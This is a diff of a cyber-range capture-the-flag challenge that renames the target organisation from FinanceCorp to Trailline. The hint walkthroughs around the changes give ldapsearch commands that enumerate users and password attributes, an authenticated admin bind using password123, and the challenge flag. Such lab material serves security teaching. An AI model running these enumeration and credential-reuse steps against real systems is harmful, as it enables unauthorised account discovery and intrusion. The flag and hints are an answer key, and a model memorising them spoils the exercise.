@@ -54,18 +54,18 @@ owner: "OpenCyberRange Curriculum"
 content_version: "2.5.3"
 reviewed_at: "2026-11-08"
 review_status: "automated static proof; live walkthrough pending"
-description: Execute the complete credential discovery and reuse chain on FinanceCorp's infrastructure to demonstrate the attack path.
+description: Execute the complete credential discovery and reuse chain on Trailline's infrastructure to demonstrate the attack path.
 scenario: |
-  Your credential reuse testing for FinanceCorp has demonstrated significant lateral 
+  Your credential reuse testing for Trailline has demonstrated significant lateral 
   movement capabilities. James Mitchell wants to see the complete attack chain: from 
   initial enumeration through credential discovery to multi-service reuse.
   
   The credential discovery and reuse chain demonstrates how enumeration leads to 
-  credential discovery, which then enables lateral movement. FinanceCorp needs to 
+  credential discovery, which then enables lateral movement. Trailline needs to 
   understand this complete attack path to prioritize remediation efforts.
   
   Your objective: Execute the complete credential discovery and reuse chain against 
-  FinanceCorp's infrastructure. From enumeration to credential discovery to multi-service 
+  Trailline's infrastructure. From enumeration to credential discovery to multi-service 
   reuse, demonstrate the full attack path and security impact.
 
 flag: "OCR{cr3d_ch41n}"
@@ -208,14 +208,14 @@ hints:
       ldapsearch -x -H ldap://<target> -s base namingContexts
       ```
 
-      This reveals the base DN (e.g., `dc=financecorp,dc=local`).
+      This reveals the base DN (e.g., `dc=trailline,dc=local`).
 
       ```bash
       # Enumerate all objects
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local"
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local"
 
       # Look for user accounts
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" "(objectClass=person)" cn uid
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" "(objectClass=person)" cn uid
       ```
 
       ### Step 3: SMB Enumeration
@@ -261,7 +261,7 @@ hints:
       ldapsearch -x -H ldap://<target> -s base namingContexts
 
       # Enumerate users
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" \
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" \
         "(objectClass=person)" cn uid userPassword description
       ```
 
@@ -315,7 +315,7 @@ hints:
       ### 2. Enumerate LDAP
       ```bash
       ldapsearch -x -H ldap://<target> -s base namingContexts
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local"
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local"
       ```
 
       ### 3. Test Credentials on All Services
@@ -340,8 +340,8 @@ hints:
 
       ### Alternative: Authenticated LDAP Query for Flag
       ```bash
-      ldapsearch -x -H ldap://<target> -D "cn=admin,dc=financecorp,dc=local" \
-        -w password123 -b "dc=financecorp,dc=local"
+      ldapsearch -x -H ldap://<target> -D "cn=admin,dc=trailline,dc=local" \
+        -w password123 -b "dc=trailline,dc=local"
       ```
 
       ### Alternative: CrackMapExec Command Execution
@@ -371,9 +371,9 @@ hints:
 
       # Step 2: Enumerate LDAP for user information
       ldapsearch -x -H ldap://<target> -s base namingContexts
-      # Output: namingContexts: dc=financecorp,dc=local
+      # Output: namingContexts: dc=trailline,dc=local
 
-      ldapsearch -x -H ldap://<target> -b "dc=financecorp,dc=local" "(objectClass=person)"
+      ldapsearch -x -H ldap://<target> -b "dc=trailline,dc=local" "(objectClass=person)"
       # Reveals user accounts, including "admin"
 
       # Step 3: Test credentials on SMB
